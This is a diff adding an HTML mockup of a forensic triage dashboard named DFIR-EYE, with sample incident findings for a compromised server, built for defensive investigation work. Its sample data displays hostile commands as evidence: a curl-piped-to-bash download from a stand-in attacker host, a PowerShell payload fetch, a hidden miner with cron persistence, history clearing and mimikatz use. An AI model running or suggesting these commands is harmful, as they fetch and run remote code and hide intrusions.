@@ -1,0 +1,749 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DFIR Triage Dashboard Mockup</title>
+    <link
+        href="https://fonts.googleapis.com/css2?family=Outfit:wght@300;400;600;700&family=JetBrains+Mono:wght@400;600&display=swap"
+        rel="stylesheet">
+    <style>
+        :root {
+            --bg-color: #0f172a;
+            --sidebar-bg: rgba(30, 41, 59, 0.7);
+            --card-bg: rgba(30, 41, 59, 0.5);
+            --accent-primary: #38bdf8;
+            --accent-secondary: #818cf8;
+            --text-primary: #f8fafc;
+            --text-secondary: #94a3b8;
+            --danger: #ef4444;
+            --warning: #f59e0b;
+            --success: #10b981;
+            --glass-border: rgba(255, 255, 255, 0.1);
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Outfit', sans-serif;
+            background: var(--bg-color);
+            color: var(--text-primary);
+            display: flex;
+            height: 100vh;
+            overflow: hidden;
+            background-image:
+                radial-gradient(at 0% 0%, rgba(56, 189, 248, 0.1) 0px, transparent 50%),
+                radial-gradient(at 100% 100%, rgba(129, 140, 248, 0.1) 0px, transparent 50%);
+        }
+
+        /* Sidebar Styling */
+        .sidebar {
+            width: 260px;
+            background: var(--sidebar-bg);
+            backdrop-filter: blur(12px);
+            border-right: 1px solid var(--glass-border);
+            display: flex;
+            flex-direction: column;
+            padding: 24px;
+            transition: all 0.3s ease;
+        }
+
+        .logo {
+            font-size: 24px;
+            font-weight: 700;
+            color: var(--accent-primary);
+            margin-bottom: 48px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+
+        .nav {
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+        }
+
+        .nav-item {
+            padding: 12px 16px;
+            border-radius: 12px;
+            color: var(--text-secondary);
+            text-decoration: none;
+            font-weight: 500;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            transition: all 0.2s ease;
+        }
+
+        .nav-item:hover {
+            background: rgba(255, 255, 255, 0.05);
+            color: var(--text-primary);
+        }
+
+        .nav-item.active {
+            background: rgba(56, 189, 248, 0.1);
+            color: var(--accent-primary);
+            border: 1px solid rgba(56, 189, 248, 0.2);
+        }
+
+        /* Main Content Styling */
+        .main-content {
+            flex: 1;
+            padding: 32px;
+            overflow-y: auto;
+            position: relative;
+        }
+
+        header {
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-end;
+            margin-bottom: 40px;
+        }
+
+        .header-title h1 {
+            font-size: 32px;
+            font-weight: 700;
+            margin-bottom: 4px;
+            background: linear-gradient(to right, #fff, #94a3b8);
+            -webkit-background-clip: text;
+            background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .header-title p {
+            color: var(--text-secondary);
+        }
+
+        .client-badge {
+            background: rgba(56, 189, 248, 0.1);
+            color: var(--accent-primary);
+            padding: 8px 16px;
+            border-radius: 20px;
+            font-size: 14px;
+            font-weight: 600;
+            border: 1px solid rgba(56, 189, 248, 0.2);
+        }
+
+        /* Dashboard Grid */
+        .dashboard-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 24px;
+            margin-bottom: 32px;
+        }
+
+        .stat-card {
+            background: var(--card-bg);
+            backdrop-filter: blur(8px);
+            border: 1px solid var(--glass-border);
+            padding: 24px;
+            border-radius: 24px;
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .stat-card::after {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: radial-gradient(circle at top right, rgba(56, 189, 248, 0.1), transparent 70%);
+            pointer-events: none;
+        }
+
+        .stat-label {
+            color: var(--text-secondary);
+            font-size: 14px;
+            font-weight: 500;
+        }
+
+        .stat-value {
+            font-size: 28px;
+            font-weight: 700;
+            color: var(--text-primary);
+        }
+
+        .stat-trend {
+            font-size: 12px;
+            display: flex;
+            align-items: center;
+            gap: 4px;
+        }
+
+        .trend-up {
+            color: var(--danger);
+        }
+
+        .trend-down {
+            color: var(--success);
+        }
+
+        /* Complex Widgets */
+        .widget-row {
+            display: grid;
+            grid-template-columns: 2fr 1fr;
+            gap: 24px;
+            margin-bottom: 24px;
+        }
+
+        .widget {
+            background: var(--card-bg);
+            backdrop-filter: blur(8px);
+            border: 1px solid var(--glass-border);
+            border-radius: 24px;
+            padding: 24px;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .widget-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+
+        .widget-title {
+            font-size: 18px;
+            font-weight: 600;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        /* Process Tree Mockup */
+        .process-tree {
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+        }
+
+        .process-node {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            padding: 10px 16px;
+            border-radius: 12px;
+            background: rgba(255, 255, 255, 0.03);
+            border: 1px solid transparent;
+            font-size: 14px;
+            transition: all 0.2s ease;
+        }
+
+        .process-node:hover {
+            background: rgba(255, 255, 255, 0.05);
+            border-color: var(--glass-border);
+        }
+
+        .process-node.suspicious {
+            border-color: rgba(239, 68, 68, 0.3);
+            background: rgba(239, 68, 68, 0.05);
+        }
+
+        .node-indent {
+            width: 20px;
+            height: 20px;
+            border-left: 2px solid var(--glass-border);
+            border-bottom: 2px solid var(--glass-border);
+            margin-top: -10px;
+            margin-left: 10px;
+        }
+
+        .badge {
+            font-size: 10px;
+            padding: 2px 6px;
+            border-radius: 4px;
+            text-transform: uppercase;
+            font-weight: 700;
+        }
+
+        .badge-danger {
+            background: var(--danger);
+            color: white;
+        }
+
+        .badge-warning {
+            background: var(--warning);
+            color: #000;
+        }
+
+        .badge-info {
+            background: var(--accent-primary);
+            color: #000;
+        }
+
+        .pid {
+            color: var(--text-secondary);
+            font-family: 'JetBrains Mono', monospace;
+            width: 60px;
+        }
+
+        .pname {
+            font-weight: 600;
+            flex: 1;
+        }
+
+        .puser {
+            color: var(--text-secondary);
+            width: 100px;
+        }
+
+        /* Command Timeline */
+        .timeline {
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+        }
+
+        .timeline-item {
+            display: flex;
+            gap: 16px;
+            position: relative;
+        }
+
+        .timeline-item::before {
+            content: '';
+            position: absolute;
+            left: 7px;
+            top: 24px;
+            bottom: -20px;
+            width: 2px;
+            background: var(--glass-border);
+        }
+
+        .timeline-item:last-child::before {
+            display: none;
+        }
+
+        .time-dot {
+            width: 16px;
+            height: 16px;
+            border-radius: 50%;
+            background: var(--bg-color);
+            border: 3px solid var(--accent-secondary);
+            z-index: 1;
+        }
+
+        .time-dot.alert {
+            border-color: var(--danger);
+        }
+
+        .timeline-content {
+            flex: 1;
+            background: rgba(255, 255, 255, 0.03);
+            padding: 12px 16px;
+            border-radius: 12px;
+        }
+
+        .timeline-header {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 6px;
+            font-size: 12px;
+        }
+
+        .timestamp {
+            color: var(--text-secondary);
+        }
+
+        .cmd-text {
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 13px;
+            color: var(--accent-primary);
+            word-break: break-all;
+        }
+
+        .cmd-highlight {
+            color: var(--danger);
+            font-weight: 700;
+        }
+
+        /* Risk List */
+        .risk-list {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+        }
+
+        .risk-item {
+            padding: 12px;
+            border-radius: 12px;
+            border-left: 4px solid var(--danger);
+            background: rgba(239, 68, 68, 0.05);
+        }
+
+        .risk-item.med {
+            border-left-color: var(--warning);
+            background: rgba(245, 158, 11, 0.05);
+        }
+
+        .risk-item-title {
+            font-weight: 600;
+            font-size: 14px;
+            margin-bottom: 4px;
+        }
+
+        .risk-item-desc {
+            font-size: 12px;
+            color: var(--text-secondary);
+        }
+
+        /* Animations */
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+                transform: translateY(10px);
+            }
+
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .animate-fade-in {
+            animation: fadeIn 0.5s ease forwards;
+        }
+
+        ::-webkit-scrollbar {
+            width: 8px;
+        }
+
+        ::-webkit-scrollbar-track {
+            background: transparent;
+        }
+
+        ::-webkit-scrollbar-thumb {
+            background: var(--glass-border);
+            border-radius: 4px;
+        }
+
+        ::-webkit-scrollbar-thumb:hover {
+            background: rgba(255, 255, 255, 0.2);
+        }
+    </style>
+</head>
+
+<body>
+    <aside class="sidebar">
+        <div class="logo">
+            <span>🛡️</span> DFIR-EYE
+        </div>
+        <nav class="nav">
+            <a href="#" class="nav-item active">
+                <span>📊</span> Overview
+            </a>
+            <a href="#" class="nav-item">
+                <span>🌳</span> Process Tree
+            </a>
+            <a href="#" class="nav-item">
+                <span>🌐</span> Network Map
+            </a>
+            <a href="#" class="nav-item">
+                <span>📜</span> Command Logs
+            </a>
+            <a href="#" class="nav-item">
+                <span>⏰</span> Persistence
+            </a>
+            <a href="#" class="nav-item">
+                <span>💾</span> Memory Analysis
+            </a>
+        </nav>
+
+        <div style="margin-top: auto; padding-top: 24px; border-top: 1px solid var(--glass-border);">
+            <div style="display: flex; align-items: center; gap: 12px; padding: 12px;">
+                <div
+                    style="width: 32px; height: 32px; border-radius: 8px; background: var(--accent-secondary); display: flex; align-items: center; justify-content: center; font-weight: bold;">
+                    A</div>
+                <div>
+                    <div style="font-size: 14px; font-weight: 600;">Arsene</div>
+                    <div style="font-size: 12px; color: var(--text-secondary);">Incident Responder</div>
+                </div>
+            </div>
+        </div>
+    </aside>
+
+    <main class="main-content">
+        <header>
+            <div class="header-title">
+                <h1>Triage Analytics Dashboard</h1>
+                <p>Security investigation overview for target endpoint</p>
+            </div>
+            <div style="display: flex; gap: 12px; align-items: center;">
+                <div class="client-badge">
+                    ● Linux-Web-Prod-01
+                </div>
+                <button
+                    style="background: var(--accent-primary); color: #000; border: none; padding: 10px 20px; border-radius: 12px; font-weight: 600; cursor: pointer;">
+                    Generate Report
+                </button>
+            </div>
+        </header>
+
+        <div class="dashboard-grid">
+            <div class="stat-card animate-fade-in" style="animation-delay: 0.1s">
+                <span class="stat-label">Total Processes</span>
+                <span class="stat-value">248</span>
+                <span class="stat-trend trend-up">↑ 12 suspicious items</span>
+            </div>
+            <div class="stat-card animate-fade-in" style="animation-delay: 0.2s">
+                <span class="stat-label">Network Conns</span>
+                <span class="stat-value">42</span>
+                <span class="stat-trend trend-up">↑ 3 unusual IPs</span>
+            </div>
+            <div class="stat-card animate-fade-in" style="animation-delay: 0.3s">
+                <span class="stat-label">Persist Items</span>
+                <span class="stat-value">15</span>
+                <span class="stat-trend">Unchanged from last triage</span>
+            </div>
+            <div class="stat-card animate-fade-in" style="animation-delay: 0.4s">
+                <span class="stat-label">Risk Score</span>
+                <span class="stat-value" style="color: var(--danger)">78/100</span>
+                <span class="stat-trend trend-up">High Priority</span>
+            </div>
+        </div>
+
+        <div class="widget-row">
+            <div class="widget animate-fade-in" style="animation-delay: 0.5s">
+                <div class="widget-header">
+                    <h2 class="widget-title">Process Hierarchy Flow</h2>
+                    <span style="font-size: 12px; color: var(--accent-primary); cursor: pointer;">View Interactive Tree
+                        →</span>
+                </div>
+                <div class="process-tree">
+                    <div class="process-node">
+                        <span class="pid">1</span>
+                        <span class="pname">systemd</span>
+                        <span class="puser">root</span>
+                        <span class="badge badge-info">System</span>
+                    </div>
+                    <div style="padding-left: 20px;">
+                        <div class="node-indent"></div>
+                        <div class="process-node">
+                            <span class="pid">1204</span>
+                            <span class="pname">sshd</span>
+                            <span class="puser">root</span>
+                            <span class="badge badge-info">Network</span>
+                        </div>
+                        <div style="padding-left: 20px;">
+                            <div class="node-indent"></div>
+                            <div class="process-node suspicious">
+                                <span class="pid">25410</span>
+                                <span class="pname">sshd: arsene [priv]</span>
+                                <span class="puser">root</span>
+                                <span class="badge badge-warning">Active</span>
+                            </div>
+                            <div style="padding-left: 20px;">
+                                <div class="node-indent"></div>
+                                <div class="process-node">
+                                    <span class="pid">25415</span>
+                                    <span class="pname">bash</span>
+                                    <span class="puser">arsene</span>
+                                </div>
+                                <div style="padding-left: 20px;">
+                                    <div class="node-indent"></div>
+                                    <div class="process-node suspicious">
+                                        <span class="pid">25580</span>
+                                        <span class="pname">curl -sSfL https://bad-actor.io/shell.sh | bash</span>
+                                        <span class="puser">arsene</span>
+                                        <span class="badge badge-danger">CRITICAL</span>
+                                    </div>
+                                    <div style="padding-left: 20px;">
+                                        <div class="node-indent"></div>
+                                        <div class="process-node suspicious">
+                                            <span class="pid">25581</span>
+                                            <span class="pname">./.hidden_miner --algo rx/0</span>
+                                            <span class="puser">arsene</span>
+                                            <span class="badge badge-danger">MALWARE</span>
+                                        </div>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="widget animate-fade-in" style="animation-delay: 0.6s">
+                <div class="widget-header">
+                    <h2 class="widget-title">Security Indicators</h2>
+                </div>
+                <div class="risk-list">
+                    <div class="risk-item">
+                        <div class="risk-item-title">Pipe to Shell Execution</div>
+                        <div class="risk-item-desc">Execution of curl piped directly to bash detected in process 25580.
+                        </div>
+                    </div>
+                    <div class="risk-item">
+                        <div class="risk-item-title">Unauthorized Outbound Connection</div>
+                        <div class="risk-item-desc">Process 'hidden_miner' connecting to 45.12.33.111:4444 (Suspected
+                            C2).</div>
+                    </div>
+                    <div class="risk-item med">
+                        <div class="risk-item-title">Hidden File Found</div>
+                        <div class="risk-item-desc">Executed file located at /tmp/.hidden_miner.</div>
+                    </div>
+                    <div class="risk-item med">
+                        <div class="risk-item-title">Privileged Login</div>
+                        <div class="risk-item-desc">User 'arsene' logged in via SSH from unusual IP 203.0.113.45.</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div class="widget-row" style="grid-template-columns: 1fr 1fr;">
+            <div class="widget animate-fade-in" style="animation-delay: 0.7s">
+                <div class="widget-header">
+                    <h2 class="widget-title">Linux Command Timeline</h2>
+                </div>
+                <div class="timeline">
+                    <div class="timeline-item">
+                        <div class="time-dot"></div>
+                        <div class="timeline-content">
+                            <div class="timeline-header">
+                                <span class="timestamp">2026-01-23 00:15:32</span>
+                                <span>arsene</span>
+                            </div>
+                            <div class="cmd-text">ls -la /var/www/html</div>
+                        </div>
+                    </div>
+                    <div class="timeline-item">
+                        <div class="time-dot alert"></div>
+                        <div class="timeline-content">
+                            <div class="timeline-header">
+                                <span class="timestamp">2026-01-23 00:16:10</span>
+                                <span>arsene</span>
+                            </div>
+                            <div class="cmd-text"><span class="cmd-highlight">curl</span> -sSfL
+                                https://bad-actor.io/shell.sh | <span class="cmd-highlight">bash</span></div>
+                        </div>
+                    </div>
+                    <div class="timeline-item">
+                        <div class="time-dot alert"></div>
+                        <div class="timeline-content">
+                            <div class="timeline-header">
+                                <span class="timestamp">2026-01-23 00:16:15</span>
+                                <span>arsene</span>
+                            </div>
+                            <div class="cmd-text"><span class="cmd-highlight">chmod +x</span> /tmp/.hidden_miner</div>
+                        </div>
+                    </div>
+                    <div class="timeline-item">
+                        <div class="time-dot"></div>
+                        <div class="timeline-content">
+                            <div class="timeline-header">
+                                <span class="timestamp">2026-01-23 00:17:01</span>
+                                <span>arsene</span>
+                            </div>
+                            <div class="cmd-text">history -c</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="widget animate-fade-in" style="animation-delay: 0.8s">
+                <div class="widget-header">
+                    <h2 class="widget-title">Persistence & Autoruns</h2>
+                </div>
+                <table style="width: 100%; border-collapse: collapse; font-size: 14px;">
+                    <thead>
+                        <tr
+                            style="text-align: left; border-bottom: 2px solid var(--glass-border); color: var(--text-secondary);">
+                            <th style="padding: 12px 8px;">Type</th>
+                            <th style="padding: 12px 8px;">Name / Location</th>
+                            <th style="padding: 12px 8px;">Command</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr style="border-bottom: 1px solid var(--glass-border);">
+                            <td style="padding: 12px 8px;"><span class="badge badge-info">Cron</span></td>
+                            <td style="padding: 12px 8px;">/etc/cron.d/sync</td>
+                            <td style="padding: 12px 8px; font-family: monospace;">@reboot /tmp/.hidden_miner</td>
+                        </tr>
+                        <tr style="border-bottom: 1px solid var(--glass-border);">
+                            <td style="padding: 12px 8px;"><span class="badge badge-info">Systemd</span></td>
+                            <td style="padding: 12px 8px;">web-optimizer.service</td>
+                            <td style="padding: 12px 8px; font-family: monospace;">/usr/bin/python3 /opt/opt.py</td>
+                        </tr>
+                        <tr style="border-bottom: 1px solid var(--glass-border);">
+                            <td style="padding: 12px 8px;"><span class="badge badge-info">Startup</span></td>
+                            <td style="padding: 12px 8px;">.bashrc</td>
+                            <td style="padding: 12px 8px; font-family: monospace;">alias sudo='sudo '</td>
+                        </tr>
+                    </tbody>
+                </table>
+            </div>
+        </div>
+        <div class="widget-row" style="grid-template-columns: 1fr 1fr;">
+            <div class="widget animate-fade-in" style="animation-delay: 0.9s">
+                <div class="widget-header">
+                    <h2 class="widget-title">Windows Event Log Analysis</h2>
+                </div>
+                <div class="risk-list">
+                    <div class="risk-item">
+                        <div class="risk-item-title">Event ID 4624 - Successful Logon</div>
+                        <div class="risk-item-desc">User: ADMIN-PC\Arsene | Source IP: 192.168.1.50 | Type: 3 (Network)
+                        </div>
+                    </div>
+                    <div class="risk-item">
+                        <div class="risk-item-title">Event ID 4698 - Scheduled Task Created</div>
+                        <div class="risk-item-desc">Task Name: "Windows Update Meta" | Command: C:\Windows\Temp\svc.exe
+                        </div>
+                    </div>
+                    <div class="risk-item med">
+                        <div class="risk-item-title">Event ID 4104 - PowerShell Script</div>
+                        <div class="risk-item-desc">ScriptBlock: Invoke-WebRequest -Uri http://hacker.com/payload.ps1
+                            ...</div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="widget animate-fade-in" style="animation-delay: 1.0s">
+                <div class="widget-header">
+                    <h2 class="widget-title">Application Execution Evidence</h2>
+                </div>
+                <table style="width: 100%; border-collapse: collapse; font-size: 14px;">
+                    <thead>
+                        <tr
+                            style="text-align: left; border-bottom: 2px solid var(--glass-border); color: var(--text-secondary);">
+                            <th style="padding: 12px 8px;">Source</th>
+                            <th style="padding: 12px 8px;">Application</th>
+                            <th style="padding: 12px 8px;">Last Run</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr style="border-bottom: 1px solid var(--glass-border);">
+                            <td style="padding: 12px 8px;"><span class="badge badge-info">Prefetch</span></td>
+                            <td style="padding: 12px 8px;">POWERSHELL.EXE</td>
+                            <td style="padding: 12px 8px;">2026-01-23 00:45:12</td>
+                        </tr>
+                        <tr style="border-bottom: 1px solid var(--glass-border);">
+                            <td style="padding: 12px 8px;"><span class="badge badge-info">Amcache</span></td>
+                            <td style="padding: 12px 8px;">mimikatz.exe</td>
+                            <td style="padding: 12px 8px;">2026-01-22 23:30:05</td>
+                        </tr>
+                        <tr style="border-bottom: 1px solid var(--glass-border);">
+                            <td style="padding: 12px 8px;"><span class="badge badge-info">UserAssist</span></td>
+                            <td style="padding: 12px 8px;">cmd.exe</td>
+                            <td style="padding: 12px 8px;">Run Count: 42</td>
+                        </tr>
+                    </tbody>
+                </table>
+            </div>
+        </div>
+    </main>
+</body>
+
+</html>
